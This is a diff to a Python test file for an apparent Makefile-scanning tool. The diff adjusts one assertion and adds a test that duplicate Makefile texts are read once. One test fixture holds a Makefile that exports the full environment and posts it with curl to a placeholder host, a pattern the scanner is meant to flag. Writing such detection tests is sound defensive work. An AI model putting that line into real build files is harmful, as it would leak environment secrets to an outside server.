@@ -645,4 +645,10 @@ def test_a_bare_export_directive_is_no_environment_print(line):
 def test_a_bare_export_stays_a_reading_of_a_recipe_line_and_exports_with_a_name_keep_their_readings():
     assert _lines("all:\n\texport\n") == [(2, "U")]
     assert _lines("export FOO\nall:\n\techo hi\n") == []
-    assert (1, "Us") in _lines(f"export X := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n")
+    assert (1, "Us") in _lines("export X := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n")
+
+
+def test_a_doubtful_text_equal_to_a_certain_one_is_read_once_as_certain():
+    sources = list(textmap.sources(_package({"Makefile": "all:\n\techo hi\n"})))
+    texts = [s.text for s in sources if s.via == "makefile"]
+    assert len(texts) == len(set(texts))
